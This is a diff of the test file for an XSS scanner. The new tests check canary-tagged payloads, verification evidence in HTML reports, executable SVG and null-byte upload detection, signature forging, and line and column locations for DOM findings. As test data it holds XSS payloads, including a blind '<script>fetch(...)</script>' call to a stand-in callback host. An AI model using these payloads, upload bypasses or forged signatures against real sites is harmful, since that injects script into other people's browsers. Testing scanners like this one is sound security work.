@@ -442,7 +442,34 @@ try {
     assert.ok(html.includes('VULNERABLE'));
     assert.ok(html.includes('innerHTML'));
     assert.ok(html.includes('class="cards"'));
-    console.log('PASS reports: structured JSON and styled HTML written and valid');
+    const evidenceReport = {
+      ...report,
+      summary: { ...report.summary, verificationAttempts: 3 },
+      pages: [{
+        ...report.pages[0],
+        reflectedXss: [{
+          ...results[0],
+          verified: true,
+          verification: {
+            verified: 2,
+            required: 2,
+            controlUrl: `${base}/search`,
+            reason: 'canary executed repeatedly',
+            attempts: [
+              { kind: 'control', dialogs: [] },
+              { kind: 'attack', attempt: 1, dialogs: [{ type: 'alert', message: '123456' }] },
+              { kind: 'attack', attempt: 2, dialogs: [{ type: 'alert', message: '123456' }] },
+            ],
+          },
+        }],
+      }],
+    };
+    const evidencePaths = await writeReports(reportDir, evidenceReport);
+    const evidenceHtml = await readFile(evidencePaths.htmlPath, 'utf8');
+    assert.ok(evidenceHtml.includes('Verification evidence'), 'verification evidence section should render');
+    assert.ok(evidenceHtml.includes('123456'), 'dialog evidence should render');
+    assert.ok(evidenceHtml.includes('2/2'), 'repeat count should render');
+    console.log('PASS reports: structured JSON, styled HTML, and verification evidence written and valid');
   } finally {
     await rm(reportDir, { recursive: true, force: true });
   }
@@ -491,14 +518,17 @@ try {
 
   const nameResults = await scanParamNames(`${base}/nameinj`, ['search']);
   assert.ok(nameResults.some((r) => r.vulnerable && r.viaName), 'param-name injection should be detected');
-  console.log('PASS scanner: param-name injection scanning');
+  assert.ok(nameResults.filter((r) => r.vulnerable).every((r) => r.canary && r.payload.includes(r.canary)), 'param-name payloads should carry canaries');
+  console.log('PASS scanner: param-name injection scanning with canaries');
 
   const nameScripts = [{ url: 'http://x/nameinj.js', code: `var key = 'search'; $scope.value = $parse(key)($scope.query);` }];
   const nameFindings = scanDomXss(nameScripts, { paramNames: ['search'] });
   assert.ok(nameFindings.some((f) => f.sink === '$parse' && f.source === 'paramName:search'), 'param name flowing into $parse should be flagged');
   console.log('PASS dom: param-name to $parse taint detection');
 
-  const { setExtraPayloads, payloadsFor, overlongEncode } = await import('../src/core/generator.js');
+  const { setExtraPayloads, payloadsFor, payloadVariantsFor, withCanary, overlongEncode } = await import('../src/core/generator.js');
+  assert.equal(withCanary('<script>alert(1)</script>', '123456'), '<script>alert(123456)</script>', 'numeric canary replacement');
+  assert.ok(payloadVariantsFor('script').some((p) => p.includes(String.fromCharCode(92) + 'u0061lert(1)')), 'JavaScript Unicode variant should be generated');
   setExtraPayloads('html', [`<script>fetch('https://callback.example/x')</script>`]);
   assert.ok(payloadsFor('html').some((p) => p.includes('callback.example')), 'extra blind payloads included');
   console.log('PASS generator: extra blind payloads');
@@ -520,7 +550,9 @@ try {
   assert.ok(!audit.accepted.some((a) => a.filename === 'xkm.html'), 'HTML upload should be blocked');
   assert.ok(audit.executable.some((e) => e.filename === 'xkm.svg' && e.contentType.includes('svg')), 'SVG served as image/svg+xml should be flagged executable');
   assert.ok(audit.executable.some((e) => e.filename.includes('\0') && e.contentType.includes('html')), 'null-byte filename bypass should be flagged executable');
-  console.log('PASS uploads: audit detects executable SVG and null-byte uploads');
+  const svgEvidence = audit.executable.find((e) => e.filename === 'xkm.svg');
+  assert.ok(new TextDecoder().decode(uploaded.get('xkm.svg')).includes(`alert(${svgEvidence.canary})`), 'uploaded script should contain its canary');
+  console.log('PASS uploads: audit detects executable SVG and null-byte uploads with canaries');
 
   const { parseCSP, detectPageCSP, scriptPolicySummary, detectServerError } = await import('../src/modules/csp.js');
   const csp1 = parseCSP("default-src https://x.hacky.uk/static/; img-src https://hacky.uk/; style-src 'unsafe-inline';");
@@ -543,8 +575,10 @@ try {
   assert.equal(signedForms.length, 1, 'signed form should be detected');
   assert.equal(signedForms[0].sigField, 'sig');
   const forged = await forgeAndScan(signedForms[0]);
-  assert.ok(forged.some((r) => r.vulnerable && r.viaSignature), 'forged signature should yield reflected XSS');
-  console.log('PASS signature: client-side signature forging detects reflected XSS');
+  const forgedResult = forged.find((r) => r.vulnerable && r.viaSignature);
+  assert.ok(forgedResult, 'forged signature should yield reflected XSS');
+  assert.ok(forgedResult.canary && forgedResult.payload.includes(forgedResult.canary), 'signed payload should carry its canary');
+  console.log('PASS signature: client-side signature forging detects reflected XSS with canary');
 
   const { c, badge } = await import('../src/modules/output.js');
   process.env.NO_COLOR = '1';
@@ -587,6 +621,14 @@ try {
   assert.equal(raw.confidence, 'high', 'unsanitized flow marked high confidence');
   assert.equal(raw.sanitized, false, 'sanitized flag false for raw flow');
   console.log('PASS dom: sanitizer-aware confidence downgrade');
+
+  const locatedFindings = scanDomXss([{
+    url: 'http://x/lines.js',
+    code: 'var h = location.hash;\ndocument.getElementById("x").innerHTML = h;',
+  }]);
+  assert.equal(locatedFindings[0].line, 2, 'DOM finding should include source line');
+  assert.ok(locatedFindings[0].column > 0, 'DOM finding should include source column');
+  console.log('PASS dom: source line and column evidence');
 
   console.log('\nAll tests passed.');
 } finally {
